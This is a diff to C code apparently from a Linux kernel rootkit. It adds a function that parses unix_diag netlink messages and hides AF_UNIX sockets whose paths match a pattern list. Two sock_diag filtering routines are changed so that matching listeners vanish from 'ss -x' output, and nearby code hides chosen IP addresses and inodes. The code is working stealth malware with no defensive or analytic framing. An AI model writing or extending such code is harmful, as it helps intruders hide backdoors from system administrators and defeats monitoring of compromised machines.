@@ -42,6 +42,41 @@ static inline bool is_hidden_ipv4(__be32 addr) {
 static inline bool is_hidden_ipv6(const struct in6_addr *addr) {
     return ipv6_addr_equal(addr, &ipv6_ip_);
 }
+/* True when the sun_path carried in a unix_diag UNIX_DIAG_NAME attribute
+ * matches a hidden pattern. ss -x multi-dumps with UDIAG_SHOW_NAME and gives
+ * us the path here; the socket's inode is NOT in the hidden-inode list (that
+ * list is only filled from the audit path), so path matching is what hides
+ * a pattern-named AF_UNIX listener from `ss -x`. The attribute is
+ * rtattr-style: rta_len (aligned), rta_type, then the raw bytes. */
+static notrace bool unix_diag_name_hidden(const struct nlmsghdr *nlh)
+{
+    int alen = (int)nlh->nlmsg_len - (int)NLMSG_LENGTH(sizeof(struct unix_diag_msg));
+    struct rtattr *rta;
+    int i;
+
+    if (alen <= 0)
+        return false;
+    rta = (struct rtattr *)((char *)NLMSG_DATA(nlh) +
+                            NLMSG_ALIGN(sizeof(struct unix_diag_msg)));
+    while (RTA_OK(rta, alen)) {
+        if (rta->rta_type == UNIX_DIAG_NAME) {
+            const char *name = (const char *)RTA_DATA(rta);
+            int nlen = (int)RTA_PAYLOAD(rta);
+            char tmp[108];
+            if (nlen <= 0)
+                return false;
+            nlen = min(nlen, (int)sizeof(tmp) - 1);
+            memcpy(tmp, name, nlen);
+            tmp[nlen] = '\0';
+            for (i = 0; nch_patterns[i] != NULL; i++)
+                if (strstr(tmp, nch_patterns[i]))
+                    return true;
+            return false;
+        }
+        rta = RTA_NEXT(rta, alen);
+    }
+    return false;
+}
 
 static notrace bool should_hide_sock(struct sock *sk)
 {
@@ -365,7 +400,8 @@ notrace long filter_sock_diag_messages(unsigned char *buf, long len)
                 }
             } else if (family == AF_UNIX) {
                 struct unix_diag_msg *udm = NLMSG_DATA(nlh);
-                if (udm->udiag_ino && is_inode_hidden(udm->udiag_ino)) {
+                if ((udm->udiag_ino && is_inode_hidden(udm->udiag_ino)) ||
+                    unix_diag_name_hidden(nlh)) {
                     hide = true;
                     any_filtered = true;
                 }
@@ -551,7 +587,8 @@ notrace int nch_filter_diag_skb(struct sk_buff *skb)
             } else if (family == AF_UNIX &&
                        nlh->nlmsg_len >= NLMSG_LENGTH(sizeof(struct unix_diag_msg))) {
                 struct unix_diag_msg *udm = (struct unix_diag_msg *)NLMSG_DATA(nlh);
-                if (udm->udiag_ino && is_inode_hidden(udm->udiag_ino)) {
+                if ((udm->udiag_ino && is_inode_hidden(udm->udiag_ino)) ||
+                    unix_diag_name_hidden(nlh)) {
                     hide = true;
                     filtered = true;
                 }
